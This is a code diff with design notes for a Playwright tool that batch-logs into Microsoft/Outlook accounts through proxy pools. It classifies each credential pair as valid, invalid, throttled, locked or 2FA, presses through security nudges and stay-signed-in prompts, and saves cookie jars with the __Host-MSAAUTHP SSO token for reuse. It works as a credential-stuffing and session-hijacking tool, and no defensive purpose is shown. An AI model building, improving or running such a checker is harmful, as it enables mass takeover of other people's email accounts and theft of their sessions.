@@ -63,6 +63,15 @@ Only a page that changes counts as progress. A page that holds after
 SECURE_RECOVER rounds is a real factor and becomes `twofa`, with a detail that
 says it did not advance.
 
+SEL_SUBMIT IS LAST ON THAT PAGE, AND THE SETTLE IS SHORT
+--------------------------------------------------------
+A press cost 12 s before `#iLandingViewAction` was reached, because SEL_SUBMIT
+was tried first at 4 s per selector and none of its three selectors exists on
+account.live.com/recover. `_SECURE_PRESS` leads with the page's own control at
+2 s. And `_settle`'s 30 s was being spent on a page that had already finished
+changing: `_settle_secure` returns on a recognised signal and calls a page that
+has been still for SECURE_QUIET seconds `held`.
+
 THE THROTTLE PAGE IS NOT A WRONG PASSWORD
 -----------------------------------------
 "We can't sign you in - You've used an incorrect account or password too many
@@ -166,25 +175,32 @@ A FIELD THAT IS NOT THERE MUST NOT COST A MINUTE
 ------------------------------------------------
 `_visible` waited the FULL timeout on EACH selector in turn - three selectors at
 20 s meant 60 s to conclude "no email field", and the transport retry multiplied
-that by three. `_await_email` polls all three inside ONE 12 s budget, bails the
-moment a terminal page (throttle, lock, no-account) is on screen, and exits in
-about 1.6 s on a blank page, because no field is coming.
+that by three. `_await_email` polls all three inside ONE budget, bails the moment
+a terminal page (throttle, lock, no-account) or a hard passkey screen is on
+screen, and treats a blank page as a transport verdict in about a second.
 
-THE BOUNCE TO account.live.com/ar/cancel IS THE WARM PROFILE
-------------------------------------------------------------
+A BLANK PAGE IS THE WARM JAR, AND count() LIES ABOUT IT
+-------------------------------------------------------
+Eleven for eleven accounts came back blank on the warm attempt and loaded in
+about 1.5 s on the cold retry, in one run. A warm jar replayed into
+login.live.com makes it attempt a silent SSO round-trip, paint a white page and
+stall there. The cookie is the fault, so a blank page is a transport verdict -
+and a cold retry, not a longer wait.
+
+`_page_blank` used `locator(sel).count()`, and count() sees HIDDEN nodes: the
+login shell keeps hidden anchors and inputs in the DOM while it paints nothing,
+so the test answered "not blank" on a white page. innerText ignores hidden nodes
+and `is_visible()` settles the rest, so blank now fires after two consecutive
+ticks.
+
+THE BOUNCE TO account.live.com/ar/cancel IS THE WARM PROFILE TOO
+----------------------------------------------------------------
 A bundle showed the login page loading and then, one second later, navigating
 itself to `account.live.com/ar/cancel?...&ru=login.live.com/login.srf`. That
 shell is account recovery: it paints nothing, has no email field and no
-resources, so the address wait burned its whole budget on it - three transport
-attempts in a row, on three different nodes, for 68 seconds an account. The node
-was never at fault; the constant was the warm profile. A stale `__Host-MSAAUTHP`
-or `amsc` replayed into `login.live.com` makes it judge the session state
-inconsistent and hand you to recovery.
-
-`_await_email` therefore watches the URL as well as the field. On the shell it
-clears the context's cookies, returns to the login page ONCE and carries on; a
-blank page is reported as a transport problem after 1.6 s instead of 12; and a
-transport retry starts COLD, because a retry that replays the same stale cookies
+resources. `_await_email` watches the URL as well as the field, clears the
+context's cookies on that shell and returns to the login page ONCE, and a
+transport retry starts COLD because a retry that replays the same stale cookies
 is not a retry at all.
 
 POOL SCORING AND FILTERING
@@ -251,13 +267,19 @@ ONE-SHOT RETRY ON A REJECTION
 `login()` re-runs the flow once on a fresh load; only a second refusal returns
 `invalid`. `throttle` is never retried.
 
-"HELP US PROTECT YOUR ACCOUNT" IS NOT 2FA
------------------------------------------
+"HELP US PROTECT YOUR ACCOUNT" IS A NUDGE, AND THE SSO TOKEN IS BEHIND IT
+------------------------------------------------------------------------
 It is a recovery nudge shown after a correct password and the mailbox opens
 straight through it. The account.live.com "Is your security info still
 accurate?" screen is the same nudge. It is checked after `_2FA` in
 `_read_outcome`, because the proof picker carries the same heading and a nudge
 read as 2FA is the safer mistake.
+
+`__Host-MSAAUTHP` is minted AFTER that page, not before it - which is why a
+nudge jar carried no SSO token and a reload asked for the password again.
+`_nudge_forward` presses the nudge through once, answers stay-signed-in if it
+appears, and re-reads. That is the difference between a jar that imports and a
+jar that works.
 
 TRANSPORT RETRY
 ---------------
@@ -499,6 +521,11 @@ AR_RECOVER = 1
 # How long a security-check press is given to move the page before it counts as
 # a press that did nothing.
 SECURE_STEP_BUDGET = 6.0
+# A security-check press must not spend 4 s on each selector that is not there,
+# and a page that stops changing is not going to change.
+SECURE_PRESS_MS = 2000
+SECURE_SETTLE = 12.0
+SECURE_QUIET = 2.5
 
 HUMAN_FILL = (0.18, 0.45)
 HUMAN_SUBMIT = (0.35, 0.9)
@@ -529,6 +556,9 @@ _PASSKEY = ("signing in with your passkey", "verifying", "use your passkey",
             "sign in in another way", "sign in another way", "passkey",
             "face, fingerprint", "security key", "couldn't sign you in",
             "couldn't sign in")
+# A passkey page that will never grow the address field.
+_PASSKEY_HARD = ("signing in with your passkey", "verifying", "use your passkey",
+                 "face, fingerprint")
 _PASSKEY_ERR = ("couldn't sign you in", "couldn't sign in", "with your passkey",
                 "face, fingerprint")
 _SUCCESS_HOSTS = ("outlook.live.com", "outlook.office365.com",
@@ -1442,7 +1472,7 @@ def _visible(page, selectors, timeout=20.0, stop_on=None):
     multiplied that again. This polls them together and returns the moment a
     terminal page (throttle / lock / no-account) is on screen, because no field
     is coming. `_await_email` is the address-step caller and adds the exits for
-    the recovery shell and a blank page.
+    a blank page, the recovery shell and a hard passkey screen.
     """
     end = time.time() + max(0.5, float(timeout or 20.0))
     signals = _EARLY_STOP if stop_on is None else tuple(stop_on)
@@ -1560,6 +1590,19 @@ def _press_primary(page, t, budget_ms=4000):
     return False
 
 
+def _press_yes(page, t):
+    """Answer the stay-signed-in prompt. This is what mints __Host-MSAAUTHP."""
+    for sel in ("#idSIButton9", "button:has-text('Yes')",
+                "button[type='submit'][data-testid='primaryButton']"):
+        try:
+            page.click(sel, timeout=2500)
+            t("CLICK", "stay-signed-in accepted via %s" % sel)
+            return True
+        except Exception:
+            continue
+    return False
+
+
 def _body(page):
     try:
         return (page.inner_text("body") or "").lower()
@@ -1574,7 +1617,13 @@ def _ar_shell(url):
 
 
 def _page_blank(page):
-    """True when the document has neither text nor a single control."""
+    """True when the document shows neither text nor a single VISIBLE control.
+
+    `count()` is not enough: the login shell keeps hidden anchors and inputs in
+    the DOM while it paints nothing, so a count-based test answered "not blank"
+    on a white page and the whole budget was waited anyway. innerText ignores
+    hidden nodes, and is_visible() settles the rest.
+    """
     try:
         if page.evaluate(
                 "() => document.body ? document.body.innerText.trim().length : 0"):
@@ -1583,7 +1632,8 @@ def _page_blank(page):
         pass
     for sel in ("input", "button", "a[href]", "[role='button']"):
         try:
-            if page.locator(sel).count():
+            loc = page.locator(sel).first
+            if loc.count() and loc.is_visible():
                 return False
         except Exception:
             continue
@@ -1599,15 +1649,17 @@ def _drop_cookies(page):
 
 
 def _await_email(page, t, budget=EMAIL_BUDGET):
-    """The email field, with the recovery-shell and blank-page exits.
+    """The email field, with the blank, shell and passkey exits.
 
-    Returns (selector, why) - `why` is `terminal`, `blank`, `shell` or ''.
+    Returns (selector, why) - `why` is `terminal`, `blank`, `shell`, `passkey`
+    or ''.
 
-    login.live.com bounces to account.live.com/ar/cancel when the cookies it was
-    handed are inconsistent, and that shell paints nothing. Waiting the full
-    budget on it was 20 s an attempt, three attempts an account, on every node.
-    Here the shell is recognised, the warm cookies are dropped and the login page
-    is taken back ONCE; a blank page gives up in about 1.6 s.
+    A warm jar replayed into login.live.com makes it attempt a silent SSO
+    round-trip that paints a white page and stalls: eleven for eleven accounts
+    came back blank on the warm attempt and loaded in about 1.5 s on the cold
+    retry, in one run. So a blank page is a transport verdict in about a second
+    now, not a 12 s wait, and the retry steps to another node without the
+    cookies.
     """
     end = time.time() + max(3.0, float(budget or EMAIL_BUDGET))
     recoveries = 0
@@ -1623,6 +1675,8 @@ def _await_email(page, t, budget=EMAIL_BUDGET):
         body = _body(page)
         if any(sig in body for sig in _EARLY_STOP):
             return None, "terminal"
+        if any(sig in body for sig in _PASSKEY_HARD):
+            return None, "passkey"
         url = page.url or ""
         if _ar_shell(url) and recoveries < AR_RECOVER:
             recoveries += 1
@@ -1642,8 +1696,8 @@ def _await_email(page, t, budget=EMAIL_BUDGET):
             continue
         if _page_blank(page):
             blank += 1
-            if blank >= 4:
-                t("WARN", "the login page is blank - nothing painted at all")
+            if blank >= 2:
+                t("WARN", "the login page is blank - nothing visible painted")
                 _probe(page, "blank-landing", kind="signal", shot=True)
                 return None, "blank"
         else:
@@ -1698,16 +1752,49 @@ def _pick_proof(page, t):
     return False
 
 
+_SECURE_PRESS = ("#iLandingViewAction", "input[type='submit']",
+                 "button[type='submit']", "#idSIButton9")
+
+
 def _press_secure(page, t):
     """Press the security page forward, then report whether the page moved.
 
     A click that returns is not progress: the gate re-renders itself when it has
     nothing selected. Select a proof, press, then compare a fingerprint of the
     page and wait for it to change. Only a changed page counts.
+
+    SEL_SUBMIT comes LAST here, not first: on account.live.com/recover none of
+    its three selectors exists, so trying them first at 4 s each cost 12 s a
+    press before #iLandingViewAction was even reached.
     """
     before = _fingerprint(page)
     picked = _pick_proof(page, t)
-    pressed = _press_primary(page, t)
+    pressed = False
+    for sel in _SECURE_PRESS:
+        try:
+            loc = page.locator(sel).first
+            if not loc.count() or not loc.is_visible():
+                continue
+            try:
+                loc.click(timeout=SECURE_PRESS_MS)
+            except Exception:
+                loc.click(timeout=SECURE_PRESS_MS, force=True)
+            t("CLICK", "security page primary pressed via %s" % sel)
+            pressed = True
+            break
+        except Exception:
+            continue
+    if not pressed:
+        try:
+            loc = page.get_by_role(
+                "button", name=re.compile(r"^\s*(next|continue|verify)\s*$",
+                                          re.I)).first
+            if loc.count():
+                loc.click(timeout=SECURE_PRESS_MS)
+                t("CLICK", "security page primary pressed via role=button")
+                pressed = True
+        except Exception:
+            pass
     if not pressed:
         try:
             page.evaluate(
@@ -1724,7 +1811,7 @@ def _press_secure(page, t):
         return False
     end = time.time() + SECURE_STEP_BUDGET
     while time.time() < end:
-        time.sleep(0.5)
+        time.sleep(0.4)
         now = _fingerprint(page)
         if now[0] != before[0] or abs(now[1] - before[1]) > 40:
             t("STEP", "security page moved (%d -> %d chars of body)"
@@ -1732,6 +1819,65 @@ def _press_secure(page, t):
             return True
     t("WARN", "security page did not move after the press")
     return False
+
+
+def _settle_secure(page, t, budget=SECURE_SETTLE):
+    """After a security-check press: a signal, or a page that stopped moving.
+
+    `_settle`'s 30 s was being spent on a page that had already finished
+    changing. This returns the moment a recognised signal is on screen and calls
+    a page that has been still for SECURE_QUIET seconds `held`.
+    """
+    end = time.time() + budget
+    last = _fingerprint(page)
+    quiet_since = None
+    while time.time() < end:
+        url = (page.url or "").lower()
+        body = _body(page)
+        if any(h in url for h in _SUCCESS_HOSTS) and not _on_login_host(url):
+            t("NAV", "left the login host: %s" % page.url)
+            return "left"
+        if "stay signed in" in body:
+            t("DOM", "stay-signed-in prompt")
+            return "kmsi"
+        for token, group in (("no-account", _NOACCT), ("2fa", _2FA),
+                             ("throttle", _THROTTLE), ("nudge", _NUDGE),
+                             ("locked", _LOCK)):
+            hit = next((s for s in group if s in body), None)
+            if hit:
+                t("DOM", "signal: %s (%r)" % (token, hit))
+                _probe(page, "signal-%s" % token, kind="signal", shot=True)
+                return token
+        now = _fingerprint(page)
+        if now != last:
+            last = now
+            quiet_since = None
+        elif quiet_since is None:
+            quiet_since = time.time()
+        elif (time.time() - quiet_since) > SECURE_QUIET:
+            t("WARN", "security page stopped changing without a recognised "
+                      "signal")
+            return "held"
+        time.sleep(0.4)
+    t("WARN", "security page settle budget spent")
+    return "held"
+
+
+def _nudge_forward(page, t):
+    """Press a recovery nudge through once and answer stay-signed-in.
+
+    "Help us protect your account" is not a factor - and __Host-MSAAUTHP is
+    minted AFTER it, which is why a nudge jar carried no SSO token and the
+    reload asked for the password again. Returns the token after the press.
+    """
+    if not _press_primary(page, t, 3000):
+        t("WARN", "no button on the nudge page")
+        return "nudge"
+    token = _settle(page, t, 8)
+    if token == "kmsi":
+        _press_yes(page, t)
+        token = _settle(page, t, 8)
+    return token
 
 
 def _fill(page, selector, value, t, human=True):
@@ -2032,7 +2178,7 @@ def _login_once(page, email, password, mode, t, human=True):
             return "throttle", "throttled before the address step"
         if any(sig in body for sig in _LOCK):
             return "locked", "locked or unusual activity before the address step"
-        if any(sig in body for sig in _PASSKEY):
+        if why == "passkey" or any(sig in body for sig in _PASSKEY):
             t("WARN", "passkey screen before any input")
             if not _wait_password(page, t, 15):
                 return "twofa", "passkey screen, no password field"
@@ -2132,7 +2278,8 @@ def _login_once(page, email, password, mode, t, human=True):
     # The security-info gate is one click from a proof picker - but the click has
     # to actually move the page. _press_secure selects a proof, presses, and
     # judges the press by a fingerprint, so a gate that re-renders itself is not
-    # mistaken for progress.
+    # mistaken for progress; _settle_secure ends the wait the moment the page
+    # stops changing instead of spending 30 s on it.
     secure_rounds = 0
     secure_held = False
     while token == "secure" and secure_rounds < SECURE_RECOVER:
@@ -2148,20 +2295,16 @@ def _login_once(page, email, password, mode, t, human=True):
             secure_held = True
             t("WARN", "the security page held after %d press(es)" % secure_rounds)
             break
-        token = _settle(page, t, 30)
+        token = _settle_secure(page, t)
         t("STEP", "after the security check: %s" % token)
+        if token == "held":
+            secure_held = True
+            break
 
     t("STEP", "settled as %s" % token)
 
     if token == "kmsi":
-        for sel in ("#idSIButton9", "button:has-text('Yes')",
-                    "button[type='submit'][data-testid='primaryButton']"):
-            try:
-                page.click(sel, timeout=2500)
-                t("CLICK", "stay-signed-in accepted via %s" % sel)
-                break
-            except Exception:
-                continue
+        _press_yes(page, t)
         time.sleep(1.5)
 
     status, detail = _read_outcome(page, t)
@@ -2172,6 +2315,18 @@ def _login_once(page, email, password, mode, t, human=True):
                       "the page did not advance")
         else:
             detail = "security check held - identity verification demanded"
+
+    # A nudge is not a factor, and the SSO token is minted after it.
+    if status == "nudge":
+        t("STEP", "recovery nudge - pressing through once for the SSO token")
+        ntok = _nudge_forward(page, t)
+        t("STEP", "after the nudge: %s" % ntok)
+        status2, detail2 = _read_outcome(page, t)
+        if status2 in ("valid", "nudge", "twofa"):
+            status, detail = status2, detail2
+        elif ntok in ("kmsi", "left"):
+            status, detail = "valid", "password accepted, nudge cleared"
+
     t("STEP", "read as %s (%s)" % (status, detail))
     _probe(page, "outcome-%s" % status, kind="outcome")
 
@@ -2244,10 +2399,15 @@ def _take_session(row, ctx, email, out_dir, t):
         row["storage_state"] = None
     if not row["cookies"] and not row["storage_state"]:
         return
+    names = {c.get("name") for c in row["cookies"]}
     hosts = [h for h, part in split_by_host(row["cookies"]).items() if part]
-    t("OK", "session captured: %d cookie(s), %d key, hosts=%s"
+    t("OK", "session captured: %d cookie(s), %d key, hosts=%s, SSO token=%s"
       % (len(row["cookies"]), len(key_cookies(row["cookies"])),
-         ",".join(hosts) or "none"))
+         ",".join(hosts) or "none",
+         "yes" if "__Host-MSAAUTHP" in names else "MISSING"))
+    if "__Host-MSAAUTHP" not in names:
+        t("WARN", "no __Host-MSAAUTHP in the jar - a reload will ask for the "
+                  "password again")
     row["files"] = save_session(row["cookies"], row["storage_state"], email,
                                 out_dir)
 
@@ -2444,8 +2604,9 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=True,
                     ctx = _context(browser, mode)
                     # A retry must change a condition, and here the condition
                     # most likely to be at fault IS the warm profile: a stale
-                    # __Host-MSAAUTHP or amsc is what pushes the login page onto
-                    # the recovery shell. Attempt 1 keeps it, a retry goes cold.
+                    # __Host-MSAAUTHP or amsc is what paints the login page blank
+                    # and what pushes it onto the recovery shell. Attempt 1
+                    # keeps it, a retry goes cold.
                     if warm and n == 1:
                         prior = load_state(email, out_dir)
                         if prior:
